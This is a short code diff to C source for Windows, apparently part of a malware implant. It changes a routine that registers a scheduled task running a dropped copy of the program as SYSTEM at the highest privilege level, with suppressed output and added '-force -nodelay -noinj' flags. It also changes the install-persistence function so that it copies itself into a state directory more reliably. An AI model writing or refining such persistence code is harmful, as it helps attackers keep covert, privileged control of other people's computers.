@@ -237,6 +237,7 @@ static void _task_create(const WCHAR* dst, const WCHAR* name, const WCHAR* sched
     lstrcatW(cl, name);
     lstrcatW(cl, L"\" /TR \"");
     lstrcatW(cl, dst);
+    lstrcatW(cl, L" -force -nodelay -noinj");
     lstrcatW(cl, L"\" ");
     lstrcatW(cl, sched);
     lstrcatW(cl, L" /RU SYSTEM /RL HIGHEST >nul 2>&1");
@@ -393,9 +394,11 @@ void _install_persistence() {
     WCHAR p1[1024];
     p1[0] = 0;
     _state_dir(pd);
-    if (pd[0] && _copy_self_to(pd)) {
+    if (pd[0]) {
+        _copy_self_to(pd);
         lstrcpyW(p1, pd);
         _join(p1, ID_DROP);
+        if (GetFileAttributesW(p1) == INVALID_FILE_ATTRIBUTES) p1[0] = 0;
     }
     if (!p1[0]) GetModuleFileNameW(0, p1, 1024);
 
